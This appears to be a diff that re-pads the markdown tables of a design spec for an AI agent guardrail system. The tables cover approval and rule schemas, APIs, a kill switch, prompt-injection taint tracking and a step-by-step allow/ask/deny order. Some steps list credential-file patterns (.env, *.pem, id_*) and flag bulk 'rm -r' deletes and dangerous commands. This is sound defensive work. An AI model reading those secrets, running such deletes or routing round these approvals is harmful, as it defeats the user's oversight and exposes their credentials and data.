@@ -29,69 +29,69 @@ Owned elsewhere and read here: `agents.permission_mode`, `can_send_messages`, `c
 
 ### 2.1 `guardrail_rules`
 
-| Column | Type | Null | Default | Notes |
-| --- | --- | --- | --- | --- |
-| `id` | TEXT | no | — | PK `rul_…` |
-| `agent_id` | TEXT | yes | NULL | FK `agents.id` ON DELETE CASCADE; NULL = every agent |
-| `effect` | TEXT | no | — | `allow` \| `ask` |
-| `matcher` | TEXT | no | — | JSON, §5.7 |
-| `tool_name` | TEXT | yes | NULL | Only for matcher kind `tool` |
-| `applies_unattended` | INTEGER | no | 0 | Allow rules only; set only from Settings (§5.14) |
-| `source` | TEXT | no | — | `approval` \| `settings` |
-| `approval_id` | TEXT | yes | NULL | FK `approvals.id` |
-| `created_by` | TEXT | no | — | Principal |
-| `enabled` | INTEGER | no | 1 | |
-| `match_count` | INTEGER | no | 0 | |
-| `last_matched_at` | INTEGER | yes | NULL | |
-| `created_at` | INTEGER | no | — | |
+| Column               | Type    | Null | Default | Notes                                                |
+| -------------------- | ------- | ---- | ------- | ---------------------------------------------------- |
+| `id`                 | TEXT    | no   | —       | PK `rul_…`                                           |
+| `agent_id`           | TEXT    | yes  | NULL    | FK `agents.id` ON DELETE CASCADE; NULL = every agent |
+| `effect`             | TEXT    | no   | —       | `allow` \| `ask`                                     |
+| `matcher`            | TEXT    | no   | —       | JSON, §5.7                                           |
+| `tool_name`          | TEXT    | yes  | NULL    | Only for matcher kind `tool`                         |
+| `applies_unattended` | INTEGER | no   | 0       | Allow rules only; set only from Settings (§5.14)     |
+| `source`             | TEXT    | no   | —       | `approval` \| `settings`                             |
+| `approval_id`        | TEXT    | yes  | NULL    | FK `approvals.id`                                    |
+| `created_by`         | TEXT    | no   | —       | Principal                                            |
+| `enabled`            | INTEGER | no   | 1       |                                                      |
+| `match_count`        | INTEGER | no   | 0       |                                                      |
+| `last_matched_at`    | INTEGER | yes  | NULL    |                                                      |
+| `created_at`         | INTEGER | no   | —       |                                                      |
 
 Index `(enabled, agent_id)`. Max 500 rows (`rule.limit_reached`).
 
 ### 2.2 `approvals`
 
-| Column | Type | Null | Default | Notes |
-| --- | --- | --- | --- | --- |
-| `id` | TEXT | no | — | PK `apr_…`; also the `decision` block id |
-| `kind` | TEXT | no | — | `tool` \| `limit` \| `budget` \| `egress` |
-| `run_id` | TEXT | no | — | FK. Index |
-| `session_id` | TEXT | no | — | FK |
-| `conversation_id` | TEXT | no | — | FK |
-| `message_id` | TEXT | yes | NULL | Message holding the decision block |
-| `step_id` | TEXT | yes | NULL | FK `tool_calls.step_id` for kind `tool` |
-| `agent_id` | TEXT | no | — | |
-| `tool_name` | TEXT | yes | NULL | |
-| `classes` | TEXT | no | `'[]'` | JSON |
-| `reason_codes` | TEXT | no | — | JSON array, §5.2 |
-| `target` | TEXT | yes | NULL | Redacted, ≤ 512 chars |
-| `details` | TEXT | no | — | JSON `[{ labelKey, value }]` |
-| `always_offered` | INTEGER | no | — | |
-| `proposed_rule` | TEXT | yes | NULL | JSON rule shown on the card |
-| `unattended` | INTEGER | no | 0 | |
-| `state` | TEXT | no | `pending` | §4.1 |
-| `requested_at` | INTEGER | no | — | |
-| `expires_at` | INTEGER | no | — | |
-| `answered_at` | INTEGER | yes | NULL | |
-| `answered_by` | TEXT | yes | NULL | Principal |
-| `answer` | TEXT | yes | NULL | `allow-once` \| `always-allow` \| `deny` |
-| `resolution_reason` | TEXT | yes | NULL | `answered` `expired` `superseded` `run_stopped` `kill_switch` |
-| `rule_id` | TEXT | yes | NULL | Rule created by `always-allow` |
-| `inbox_item_id` | TEXT | yes | NULL | L25 |
+| Column              | Type    | Null | Default   | Notes                                                         |
+| ------------------- | ------- | ---- | --------- | ------------------------------------------------------------- |
+| `id`                | TEXT    | no   | —         | PK `apr_…`; also the `decision` block id                      |
+| `kind`              | TEXT    | no   | —         | `tool` \| `limit` \| `budget` \| `egress`                     |
+| `run_id`            | TEXT    | no   | —         | FK. Index                                                     |
+| `session_id`        | TEXT    | no   | —         | FK                                                            |
+| `conversation_id`   | TEXT    | no   | —         | FK                                                            |
+| `message_id`        | TEXT    | yes  | NULL      | Message holding the decision block                            |
+| `step_id`           | TEXT    | yes  | NULL      | FK `tool_calls.step_id` for kind `tool`                       |
+| `agent_id`          | TEXT    | no   | —         |                                                               |
+| `tool_name`         | TEXT    | yes  | NULL      |                                                               |
+| `classes`           | TEXT    | no   | `'[]'`    | JSON                                                          |
+| `reason_codes`      | TEXT    | no   | —         | JSON array, §5.2                                              |
+| `target`            | TEXT    | yes  | NULL      | Redacted, ≤ 512 chars                                         |
+| `details`           | TEXT    | no   | —         | JSON `[{ labelKey, value }]`                                  |
+| `always_offered`    | INTEGER | no   | —         |                                                               |
+| `proposed_rule`     | TEXT    | yes  | NULL      | JSON rule shown on the card                                   |
+| `unattended`        | INTEGER | no   | 0         |                                                               |
+| `state`             | TEXT    | no   | `pending` | §4.1                                                          |
+| `requested_at`      | INTEGER | no   | —         |                                                               |
+| `expires_at`        | INTEGER | no   | —         |                                                               |
+| `answered_at`       | INTEGER | yes  | NULL      |                                                               |
+| `answered_by`       | TEXT    | yes  | NULL      | Principal                                                     |
+| `answer`            | TEXT    | yes  | NULL      | `allow-once` \| `always-allow` \| `deny`                      |
+| `resolution_reason` | TEXT    | yes  | NULL      | `answered` `expired` `superseded` `run_stopped` `kill_switch` |
+| `rule_id`           | TEXT    | yes  | NULL      | Rule created by `always-allow`                                |
+| `inbox_item_id`     | TEXT    | yes  | NULL      | L25                                                           |
 
 Indexes: `(state, expires_at)`, `(session_id, state)`, `(run_id)`.
 
 ### 2.3 Other tables
 
-| Table | Columns (type, null) | Keys / indexes | Purpose |
-| --- | --- | --- | --- |
-| `guardrail_decisions` | `id` INTEGER PK AUTOINCREMENT; `at` INTEGER; `run_id` TEXT; `step_id` TEXT null; `agent_id` TEXT; `principal` TEXT; `tool_name` TEXT; `classes` TEXT; `effective_mode` TEXT; `tainted` INTEGER; `unattended` INTEGER; `decision` TEXT; `reason_codes` TEXT; `rule_id` TEXT null; `approval_id` TEXT null; `args_digest` TEXT | idx `(at)`, `(run_id)` | Audit (§5.17) |
-| `session_taint` | `session_id` TEXT PK FK; `tainted_at` INTEGER; `sources` TEXT (JSON ≤ 50 `{kind, ref, origin, at}`) | — | §5.15 |
-| `run_hosts` | `run_id` TEXT; `host` TEXT; `kind` TEXT (`seen` \| `fetched_clean`); `at` INTEGER | PK `(run_id, host)` | Egress-after-taint |
-| `guardrail_first_use` | `agent_id` TEXT; `tool_name` TEXT; `class` TEXT; `approval_id` TEXT; `at` INTEGER | PK `(agent_id, tool_name, class)` | §5.5 |
-| `guardrail_recipients` | `agent_id` TEXT; `account_id` TEXT; `recipient_hash` TEXT; `first_at` INTEGER; `count` INTEGER | PK `(agent_id, account_id, recipient_hash)` | "new recipient" check |
-| `egress_hosts` | `id` INTEGER PK; `host` TEXT; `scope` TEXT (`global` \| `agent` \| `repo`); `scope_id` TEXT null; `source` TEXT (`default` \| `user` \| `approval`); `created_at` INTEGER | UNIQUE `(host, scope, scope_id)`; max 500 | §5.11 |
-| `budget_limits` | `id` TEXT PK `bud_…`; `scope` TEXT (`run` \| `agent_day` \| `workspace_month`); `agent_id` TEXT null; `limit_micro_usd` INTEGER null (null = off); `updated_at` INTEGER | UNIQUE `(scope, agent_id)` | §5.13 |
-| `run_budget_extensions` | `run_id` TEXT PK; `extra_micro_usd` INTEGER | — | Budget raised for one run |
-| `guardrail_state` | `id` INTEGER PK CHECK (id = 1); `kill_engaged` INTEGER; `engaged_at` INTEGER null; `engaged_by` TEXT null; `allow_unsandboxed` INTEGER | — | §5.16, §5.10 |
+| Table                   | Columns (type, null)                                                                                                                                                                                                                                                                                                         | Keys / indexes                              | Purpose                   |
+| ----------------------- | ---------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | ------------------------------------------- | ------------------------- |
+| `guardrail_decisions`   | `id` INTEGER PK AUTOINCREMENT; `at` INTEGER; `run_id` TEXT; `step_id` TEXT null; `agent_id` TEXT; `principal` TEXT; `tool_name` TEXT; `classes` TEXT; `effective_mode` TEXT; `tainted` INTEGER; `unattended` INTEGER; `decision` TEXT; `reason_codes` TEXT; `rule_id` TEXT null; `approval_id` TEXT null; `args_digest` TEXT | idx `(at)`, `(run_id)`                      | Audit (§5.17)             |
+| `session_taint`         | `session_id` TEXT PK FK; `tainted_at` INTEGER; `sources` TEXT (JSON ≤ 50 `{kind, ref, origin, at}`)                                                                                                                                                                                                                          | —                                           | §5.15                     |
+| `run_hosts`             | `run_id` TEXT; `host` TEXT; `kind` TEXT (`seen` \| `fetched_clean`); `at` INTEGER                                                                                                                                                                                                                                            | PK `(run_id, host)`                         | Egress-after-taint        |
+| `guardrail_first_use`   | `agent_id` TEXT; `tool_name` TEXT; `class` TEXT; `approval_id` TEXT; `at` INTEGER                                                                                                                                                                                                                                            | PK `(agent_id, tool_name, class)`           | §5.5                      |
+| `guardrail_recipients`  | `agent_id` TEXT; `account_id` TEXT; `recipient_hash` TEXT; `first_at` INTEGER; `count` INTEGER                                                                                                                                                                                                                               | PK `(agent_id, account_id, recipient_hash)` | "new recipient" check     |
+| `egress_hosts`          | `id` INTEGER PK; `host` TEXT; `scope` TEXT (`global` \| `agent` \| `repo`); `scope_id` TEXT null; `source` TEXT (`default` \| `user` \| `approval`); `created_at` INTEGER                                                                                                                                                    | UNIQUE `(host, scope, scope_id)`; max 500   | §5.11                     |
+| `budget_limits`         | `id` TEXT PK `bud_…`; `scope` TEXT (`run` \| `agent_day` \| `workspace_month`); `agent_id` TEXT null; `limit_micro_usd` INTEGER null (null = off); `updated_at` INTEGER                                                                                                                                                      | UNIQUE `(scope, agent_id)`                  | §5.13                     |
+| `run_budget_extensions` | `run_id` TEXT PK; `extra_micro_usd` INTEGER                                                                                                                                                                                                                                                                                  | —                                           | Budget raised for one run |
+| `guardrail_state`       | `id` INTEGER PK CHECK (id = 1); `kill_engaged` INTEGER; `engaged_at` INTEGER null; `engaged_by` TEXT null; `allow_unsandboxed` INTEGER                                                                                                                                                                                       | —                                           | §5.16, §5.10              |
 
 Settings keys (L26, with defaults and ranges in §5.12–§5.14): `guardrails.limits.*`,
 `guardrails.approvalExpiry.*`, `guardrails.denylistExtra[]`, `guardrails.auditRetentionDays`.
@@ -100,33 +100,33 @@ Settings keys (L26, with defaults and ranges in §5.12–§5.14): `guardrails.li
 
 ### 3.1 Queries
 
-| Name | Input | Output | Principal | Errors |
-| --- | --- | --- | --- | --- |
-| `guardrails.state` | `{}` | `{ killSwitch, sandbox: { target, status }[], allowUnsandboxed, limits, expiries }` | remote-allowed | — |
-| `guardrails.rules` | `{ agentId?, cursor? }` | Page of `RuleView` (matcher + translated preview params) | remote-allowed | — |
-| `guardrails.egress` | `{ scope?, scopeId?, cursor? }` | Page of hosts | remote-allowed | — |
-| `guardrails.budgets` | `{ agentId? }` | limits + spent per scope (from L21) | remote-allowed | — |
-| `guardrails.enforcement` | `{ agentId }` | per guarantee: `enforced` \| `partial` \| `not-enforced` + reason key (§5.18) | remote-allowed | `agent.not_found` |
-| `guardrails.explain` | `{ sessionId, toolName, args }` | `{ decision, reasons, ruleId?, alwaysOffered, proposedRule? }` (dry run) | local-only | `tool.not_found` |
-| `guardrails.audit` | `{ runId?, agentId?, from?, to?, cursor? }` | Page of decision rows | local-only | — |
-| `approvals.list` | `{ state?='pending', sessionId?, cursor? }` | Page of `ApprovalView` | remote-allowed | — |
-| `approvals.get` | `{ approvalId }` | `ApprovalView` | remote-allowed | `approval.not_found` |
+| Name                     | Input                                       | Output                                                                              | Principal      | Errors               |
+| ------------------------ | ------------------------------------------- | ----------------------------------------------------------------------------------- | -------------- | -------------------- |
+| `guardrails.state`       | `{}`                                        | `{ killSwitch, sandbox: { target, status }[], allowUnsandboxed, limits, expiries }` | remote-allowed | —                    |
+| `guardrails.rules`       | `{ agentId?, cursor? }`                     | Page of `RuleView` (matcher + translated preview params)                            | remote-allowed | —                    |
+| `guardrails.egress`      | `{ scope?, scopeId?, cursor? }`             | Page of hosts                                                                       | remote-allowed | —                    |
+| `guardrails.budgets`     | `{ agentId? }`                              | limits + spent per scope (from L21)                                                 | remote-allowed | —                    |
+| `guardrails.enforcement` | `{ agentId }`                               | per guarantee: `enforced` \| `partial` \| `not-enforced` + reason key (§5.18)       | remote-allowed | `agent.not_found`    |
+| `guardrails.explain`     | `{ sessionId, toolName, args }`             | `{ decision, reasons, ruleId?, alwaysOffered, proposedRule? }` (dry run)            | local-only     | `tool.not_found`     |
+| `guardrails.audit`       | `{ runId?, agentId?, from?, to?, cursor? }` | Page of decision rows                                                               | local-only     | —                    |
+| `approvals.list`         | `{ state?='pending', sessionId?, cursor? }` | Page of `ApprovalView`                                                              | remote-allowed | —                    |
+| `approvals.get`          | `{ approvalId }`                            | `ApprovalView`                                                                      | remote-allowed | `approval.not_found` |
 
 ### 3.2 Commands
 
-| Name | Input | Output | Principal | Errors |
-| --- | --- | --- | --- | --- |
-| `approvals.answer` | `{ approvalId, answer, ruleEdit? }` | `ApprovalView` | remote-allowed; `always-allow` and `ruleEdit` local-only | `approval.not_found`, `approval.already_resolved`, `approval.expired`, `approval.forbidden_principal`, `approval.always_not_offered`, `rule.invalid_matcher` |
-| `approvals.retry` | `{ approvalId }` (expired) | new `ApprovalView`; run back to `waiting_approval` | remote-allowed | `approval.not_expired` |
-| `approvals.continueWithout` | `{ approvalId }` (expired) | `{ ok }`; denial delivered, run resumes | remote-allowed | `approval.not_expired` |
-| `guardrails.createRule` / `updateRule` / `deleteRule` | rule fields | `RuleView` / `{ ok }` | local-only | `rule.invalid_matcher`, `rule.too_broad`, `rule.limit_reached` |
-| `guardrails.addEgressHost` / `removeEgressHost` | `{ host, scope, scopeId? }` | `{ ok }` | local-only | `egress.invalid_host`, `egress.limit_reached` |
-| `guardrails.setBudget` | `{ scope, agentId?, limitMicroUsd \| null }` | budgets | local-only | `budget.out_of_range` |
-| `guardrails.extendRunBudget` | `{ runId, extraMicroUsd }` (≤ the run limit per call) | `{ ok }` | remote-allowed | `budget.out_of_range` |
-| `guardrails.setLimits` | partial limits | limits | local-only | `limit.out_of_range` |
-| `guardrails.setAllowUnsandboxed` | `{ value }` | state | local-only | — |
-| `guardrails.engageKillSwitch` | `{}` | state | remote-allowed | — |
-| `guardrails.releaseKillSwitch` | `{ confirm: true }` | state | local-only | — |
+| Name                                                  | Input                                                 | Output                                             | Principal                                                | Errors                                                                                                                                                       |
+| ----------------------------------------------------- | ----------------------------------------------------- | -------------------------------------------------- | -------------------------------------------------------- | ------------------------------------------------------------------------------------------------------------------------------------------------------------ |
+| `approvals.answer`                                    | `{ approvalId, answer, ruleEdit? }`                   | `ApprovalView`                                     | remote-allowed; `always-allow` and `ruleEdit` local-only | `approval.not_found`, `approval.already_resolved`, `approval.expired`, `approval.forbidden_principal`, `approval.always_not_offered`, `rule.invalid_matcher` |
+| `approvals.retry`                                     | `{ approvalId }` (expired)                            | new `ApprovalView`; run back to `waiting_approval` | remote-allowed                                           | `approval.not_expired`                                                                                                                                       |
+| `approvals.continueWithout`                           | `{ approvalId }` (expired)                            | `{ ok }`; denial delivered, run resumes            | remote-allowed                                           | `approval.not_expired`                                                                                                                                       |
+| `guardrails.createRule` / `updateRule` / `deleteRule` | rule fields                                           | `RuleView` / `{ ok }`                              | local-only                                               | `rule.invalid_matcher`, `rule.too_broad`, `rule.limit_reached`                                                                                               |
+| `guardrails.addEgressHost` / `removeEgressHost`       | `{ host, scope, scopeId? }`                           | `{ ok }`                                           | local-only                                               | `egress.invalid_host`, `egress.limit_reached`                                                                                                                |
+| `guardrails.setBudget`                                | `{ scope, agentId?, limitMicroUsd \| null }`          | budgets                                            | local-only                                               | `budget.out_of_range`                                                                                                                                        |
+| `guardrails.extendRunBudget`                          | `{ runId, extraMicroUsd }` (≤ the run limit per call) | `{ ok }`                                           | remote-allowed                                           | `budget.out_of_range`                                                                                                                                        |
+| `guardrails.setLimits`                                | partial limits                                        | limits                                             | local-only                                               | `limit.out_of_range`                                                                                                                                         |
+| `guardrails.setAllowUnsandboxed`                      | `{ value }`                                           | state                                              | local-only                                               | —                                                                                                                                                            |
+| `guardrails.engageKillSwitch`                         | `{}`                                                  | state                                              | remote-allowed                                           | —                                                                                                                                                            |
+| `guardrails.releaseKillSwitch`                        | `{ confirm: true }`                                   | state                                              | local-only                                               | —                                                                                                                                                            |
 
 Permission widening through L10/L06 commands (`agents.update` turning a flag on, raising `mode`,
 widening `audience` or a grant; `sessions.setPermissionMode` raising the mode) is **local-only**;
@@ -150,17 +150,17 @@ Emitted: `approval.requested`, `approval.resolved`, `approval.expired`, `rule.cr
 
 ### 4.1 Approval
 
-| State | Event | Next | Who may trigger |
-| --- | --- | --- | --- |
-| `pending` | answer `allow-once` | `allowed` | local-desktop, device |
-| `pending` | answer `always-allow` (only if `always_offered`) | `allowed` + rule created | local-desktop |
-| `pending` | answer `deny` | `denied` | local-desktop, device |
-| `pending` | now ≥ `expires_at` | `expired` | system |
-| `pending` | new user message in the conversation (steer, L06) | `cancelled` (`superseded`) | local-desktop, device |
-| `pending` | run stopped / archived | `cancelled` (`run_stopped`) | user, system |
-| `pending` | kill switch engaged | `cancelled` (`kill_switch`) | any engaging principal |
-| `expired` | `approvals.retry` | `cancelled`; a new `pending` approval for the same call | local-desktop, device |
-| `expired` | `approvals.continueWithout` | stays `expired`; run resumes with the denial | local-desktop, device |
+| State     | Event                                             | Next                                                    | Who may trigger        |
+| --------- | ------------------------------------------------- | ------------------------------------------------------- | ---------------------- |
+| `pending` | answer `allow-once`                               | `allowed`                                               | local-desktop, device  |
+| `pending` | answer `always-allow` (only if `always_offered`)  | `allowed` + rule created                                | local-desktop          |
+| `pending` | answer `deny`                                     | `denied`                                                | local-desktop, device  |
+| `pending` | now ≥ `expires_at`                                | `expired`                                               | system                 |
+| `pending` | new user message in the conversation (steer, L06) | `cancelled` (`superseded`)                              | local-desktop, device  |
+| `pending` | run stopped / archived                            | `cancelled` (`run_stopped`)                             | user, system           |
+| `pending` | kill switch engaged                               | `cancelled` (`kill_switch`)                             | any engaging principal |
+| `expired` | `approvals.retry`                                 | `cancelled`; a new `pending` approval for the same call | local-desktop, device  |
+| `expired` | `approvals.continueWithout`                       | stays `expired`; run resumes with the denial            | local-desktop, device  |
 
 `allowed`, `denied`, `cancelled` are terminal. The answer is applied with
 `UPDATE approvals SET … WHERE id = ? AND state = 'pending'`; zero rows → `approval.already_resolved`
@@ -170,20 +170,20 @@ client sends the answer after 5 s, or immediately when the window closes.
 
 ### 4.2 Kill switch
 
-| State | Event | Next | Who |
-| --- | --- | --- | --- |
-| `off` | engage (button, tray, global shortcut, `guardrails.engageKillSwitch`) | `engaged` | local-desktop, device, main |
-| `engaged` | release with confirmation | `off` | local-desktop only |
+| State     | Event                                                                 | Next      | Who                         |
+| --------- | --------------------------------------------------------------------- | --------- | --------------------------- |
+| `off`     | engage (button, tray, global shortcut, `guardrails.engageKillSwitch`) | `engaged` | local-desktop, device, main |
+| `engaged` | release with confirmation                                             | `off`     | local-desktop only          |
 
 The state is persisted; a restart keeps it `engaged`.
 
 ### 4.3 Session taint
 
-| State | Event | Next | Who |
-| --- | --- | --- | --- |
-| `clean` | untrusted content enters model-visible context (§5.15) | `tainted` | system |
-| `tainted` | more untrusted content | `tainted` (source appended) | system |
-| `tainted` | `/clear` or "Clear conversation" (new context) | `clean` | user |
+| State     | Event                                                  | Next                        | Who    |
+| --------- | ------------------------------------------------------ | --------------------------- | ------ |
+| `clean`   | untrusted content enters model-visible context (§5.15) | `tainted`                   | system |
+| `tainted` | more untrusted content                                 | `tainted` (source appended) | system |
+| `tainted` | `/clear` or "Clear conversation" (new context)         | `clean`                     | user   |
 
 Compaction does not clean. A fork, a worker or a delegated child of a tainted session starts
 `tainted`; a tainted child's result taints its parent.
@@ -208,51 +208,51 @@ and the highest mode the runtime offers (§5.18).
 
 Evaluated in order; the first step that yields `deny` ends evaluation; `ask` reasons accumulate.
 
-| # | Check | Outcome | Reason code | Always allow offered |
-| --- | --- | --- | --- | --- |
-| 0 | Kill switch engaged | deny | `killed` | — |
-| 1 | Tool not exposed: disabled, grant `off`, account not permitted for the agent, OAuth scope not granted, removed by external-instruction restrictions (§5.6) | deny | `not_exposed` | — |
-| 2 | Any target path on the denylist (§5.9) | deny | `denylisted_path` | — |
-| 3 | Write/delete target outside write roots with `restrictToOutputDir` on | deny | `outside_scope` | — |
-| 4 | Agent flag off for a class present (`send`, `spend`, `delete`, `publish`) | deny | `flag_<class>` | — |
-| 5 | Grant `read` and a class outside `{read, network}` | deny | `grant_read_only` | — |
-| 6 | Write into `outputDir` while the agent's storage is at its limit | deny | `storage_full` | — |
-| 7 | Base table (§5.3) gives `deny` for any class | deny | `mode_<mode>` | — |
-| 8 | A user `ask` rule matches | ask | `rule_ask` | no |
-| 9 | Grant has `requiresApproval` and a class outside `{read, network}` | ask | `grant_requires_approval` | no |
-| 10 | Class `spend` present | ask | `spend` | no |
-| 11 | Session tainted and a class in `{execute, send, spend, delete, publish, computer}` (execute exempt when §5.10 sandbox is active with the default egress list) | ask | `tainted_sensitive` | no |
-| 12 | Session tainted and the tool has `persistence` | ask | `tainted_persistent` | no |
-| 13 | `remember` with `scope: workspace` | ask | `workspace_memory` | no |
-| 14 | Persistence `routine`, or a write to an instruction file (§5.15) in a mode below `full-access` | ask | `persistent_instructions` | no |
-| 15 | Read of a sensitive file (`.env`, `.env.*` except `.env.example`, `*.pem`, `*.key`, `id_*`) | ask | `sensitive_file` | yes (path rule) |
-| 16 | Unusual (§5.5): new recipient | ask | `new_recipient` | yes (recipient rule) |
-| 17 | Unusual: delete of > 50 entries, or `rm -r`/`delete_path recursive` of a directory with > 50 entries | ask | `bulk_delete` | no |
-| 18 | Unusual: command matches the dangerous-pattern table (§5.7.4) | ask | `dangerous_command` | no |
-| 19 | Unattended and a class in `{execute, send, spend, delete, publish, computer}`, unless an allow rule with `applies_unattended` matches | ask | `unattended_sensitive` | no |
-| 20 | Tainted run fetching a host not in `run_hosts`, the egress list or the integration's own hosts | ask | `tainted_new_host` | yes (host rule) |
-| — | If any ask reason so far → **ask** | | | yes only if every reason offers it |
-| 21 | A user `allow` rule matches (and the command is not opaque, §5.7) | allow | `rule_allow` | — |
-| 22 | First use of `send`, `delete`, `publish` or `computer` by this agent and tool (no row in `guardrail_first_use`) | ask | `first_use` | yes |
-| 23 | Base table (§5.3), strictest cell across the call's classes | allow / ask | `mode_<mode>` | yes |
+| #   | Check                                                                                                                                                         | Outcome     | Reason code               | Always allow offered               |
+| --- | ------------------------------------------------------------------------------------------------------------------------------------------------------------- | ----------- | ------------------------- | ---------------------------------- |
+| 0   | Kill switch engaged                                                                                                                                           | deny        | `killed`                  | —                                  |
+| 1   | Tool not exposed: disabled, grant `off`, account not permitted for the agent, OAuth scope not granted, removed by external-instruction restrictions (§5.6)    | deny        | `not_exposed`             | —                                  |
+| 2   | Any target path on the denylist (§5.9)                                                                                                                        | deny        | `denylisted_path`         | —                                  |
+| 3   | Write/delete target outside write roots with `restrictToOutputDir` on                                                                                         | deny        | `outside_scope`           | —                                  |
+| 4   | Agent flag off for a class present (`send`, `spend`, `delete`, `publish`)                                                                                     | deny        | `flag_<class>`            | —                                  |
+| 5   | Grant `read` and a class outside `{read, network}`                                                                                                            | deny        | `grant_read_only`         | —                                  |
+| 6   | Write into `outputDir` while the agent's storage is at its limit                                                                                              | deny        | `storage_full`            | —                                  |
+| 7   | Base table (§5.3) gives `deny` for any class                                                                                                                  | deny        | `mode_<mode>`             | —                                  |
+| 8   | A user `ask` rule matches                                                                                                                                     | ask         | `rule_ask`                | no                                 |
+| 9   | Grant has `requiresApproval` and a class outside `{read, network}`                                                                                            | ask         | `grant_requires_approval` | no                                 |
+| 10  | Class `spend` present                                                                                                                                         | ask         | `spend`                   | no                                 |
+| 11  | Session tainted and a class in `{execute, send, spend, delete, publish, computer}` (execute exempt when §5.10 sandbox is active with the default egress list) | ask         | `tainted_sensitive`       | no                                 |
+| 12  | Session tainted and the tool has `persistence`                                                                                                                | ask         | `tainted_persistent`      | no                                 |
+| 13  | `remember` with `scope: workspace`                                                                                                                            | ask         | `workspace_memory`        | no                                 |
+| 14  | Persistence `routine`, or a write to an instruction file (§5.15) in a mode below `full-access`                                                                | ask         | `persistent_instructions` | no                                 |
+| 15  | Read of a sensitive file (`.env`, `.env.*` except `.env.example`, `*.pem`, `*.key`, `id_*`)                                                                   | ask         | `sensitive_file`          | yes (path rule)                    |
+| 16  | Unusual (§5.5): new recipient                                                                                                                                 | ask         | `new_recipient`           | yes (recipient rule)               |
+| 17  | Unusual: delete of > 50 entries, or `rm -r`/`delete_path recursive` of a directory with > 50 entries                                                          | ask         | `bulk_delete`             | no                                 |
+| 18  | Unusual: command matches the dangerous-pattern table (§5.7.4)                                                                                                 | ask         | `dangerous_command`       | no                                 |
+| 19  | Unattended and a class in `{execute, send, spend, delete, publish, computer}`, unless an allow rule with `applies_unattended` matches                         | ask         | `unattended_sensitive`    | no                                 |
+| 20  | Tainted run fetching a host not in `run_hosts`, the egress list or the integration's own hosts                                                                | ask         | `tainted_new_host`        | yes (host rule)                    |
+| —   | If any ask reason so far → **ask**                                                                                                                            |             |                           | yes only if every reason offers it |
+| 21  | A user `allow` rule matches (and the command is not opaque, §5.7)                                                                                             | allow       | `rule_allow`              | —                                  |
+| 22  | First use of `send`, `delete`, `publish` or `computer` by this agent and tool (no row in `guardrail_first_use`)                                               | ask         | `first_use`               | yes                                |
+| 23  | Base table (§5.3), strictest cell across the call's classes                                                                                                   | allow / ask | `mode_<mode>`             | yes                                |
 
 ### 5.3 Base table: effective mode × class
 
-| Class (and location) | `plan` | `ask` | `auto-edit` | `full-access` |
-| --- | --- | --- | --- | --- |
-| no class (inert UI, `tool_search`, `delegate`, `channel_*`) | allow | allow | allow | allow |
-| `read`, inside read roots | allow | allow | allow | allow |
-| `read`, outside read roots | ask | ask | ask | allow |
-| `network` with only `read` (fetch, search, integration reads) | allow | allow | allow | allow |
-| `write`, inside write roots (files, Koda records) | deny | ask | allow | allow |
-| `write`, outside write roots (`restrictToOutputDir` off) | deny | ask | ask | allow |
-| `write` + `network` (changes something off this machine) | deny | ask | ask | allow |
-| `execute` (a shell command classified read-only by §5.7.3 counts as `read`) | deny | ask | ask | allow |
-| `send` | deny | ask | ask | allow |
-| `spend` | deny | ask | ask | ask |
-| `delete` | deny | ask | ask | allow |
-| `publish` | deny | ask | ask | allow |
-| `computer` | deny | ask | ask | allow (L23 asks once per computer-use session) |
+| Class (and location)                                                        | `plan` | `ask` | `auto-edit` | `full-access`                                  |
+| --------------------------------------------------------------------------- | ------ | ----- | ----------- | ---------------------------------------------- |
+| no class (inert UI, `tool_search`, `delegate`, `channel_*`)                 | allow  | allow | allow       | allow                                          |
+| `read`, inside read roots                                                   | allow  | allow | allow       | allow                                          |
+| `read`, outside read roots                                                  | ask    | ask   | ask         | allow                                          |
+| `network` with only `read` (fetch, search, integration reads)               | allow  | allow | allow       | allow                                          |
+| `write`, inside write roots (files, Koda records)                           | deny   | ask   | allow       | allow                                          |
+| `write`, outside write roots (`restrictToOutputDir` off)                    | deny   | ask   | ask         | allow                                          |
+| `write` + `network` (changes something off this machine)                    | deny   | ask   | ask         | allow                                          |
+| `execute` (a shell command classified read-only by §5.7.3 counts as `read`) | deny   | ask   | ask         | allow                                          |
+| `send`                                                                      | deny   | ask   | ask         | allow                                          |
+| `spend`                                                                     | deny   | ask   | ask         | ask                                            |
+| `delete`                                                                    | deny   | ask   | ask         | allow                                          |
+| `publish`                                                                   | deny   | ask   | ask         | allow                                          |
+| `computer`                                                                  | deny   | ask   | ask         | allow (L23 asks once per computer-use session) |
 
 Strictness is `deny` > `ask` > `allow`. This table matches the copy the UI already shows: Ask first
 "reads freely and asks before every change or action"; Auto-edit "edits files and drafts on its own;
@@ -261,13 +261,13 @@ commands and acts in connected apps without asking"; Plan only "never changes an
 
 ### 5.4 Integration grants (`AgentToolGrant`)
 
-| Field | Meaning |
-| --- | --- |
-| `integrationId` | An `int_…` integration or an `mcp_…` server. Forge tools (L08 git/forge table, except local `git_*`) belong to the GitHub/GitLab integration of the repo's remote. No grant row = `off`. |
-| `access: 'off'` | None of the integration's tools are exposed (step 1). |
-| `access: 'read'` | Only tools whose effective classes are within `{read, network}` are exposed; others are denied (step 5). |
-| `access: 'write'` | All of its tools are exposed; the base table and flags decide. |
-| `requiresApproval` ("Ask before acting") | Every call with a class outside `{read, network}` asks, in every mode, and cannot be turned into an allow rule (step 9). Reads stay free. |
+| Field                                    | Meaning                                                                                                                                                                                  |
+| ---------------------------------------- | ---------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- |
+| `integrationId`                          | An `int_…` integration or an `mcp_…` server. Forge tools (L08 git/forge table, except local `git_*`) belong to the GitHub/GitLab integration of the repo's remote. No grant row = `off`. |
+| `access: 'off'`                          | None of the integration's tools are exposed (step 1).                                                                                                                                    |
+| `access: 'read'`                         | Only tools whose effective classes are within `{read, network}` are exposed; others are denied (step 5).                                                                                 |
+| `access: 'write'`                        | All of its tools are exposed; the base table and flags decide.                                                                                                                           |
+| `requiresApproval` ("Ask before acting") | Every call with a class outside `{read, network}` asks, in every mode, and cannot be turned into an allow rule (step 9). Reads stay free.                                                |
 
 An integration account is usable only if `IntegrationAccount.agentIds` contains the agent; a call
 names an account or uses the default one. Tools requiring an OAuth scope that is not `granted` are
@@ -275,14 +275,14 @@ not exposed.
 
 ### 5.5 Agent flags (`AgentPermissions`)
 
-| Field | Meaning | Default (L10) |
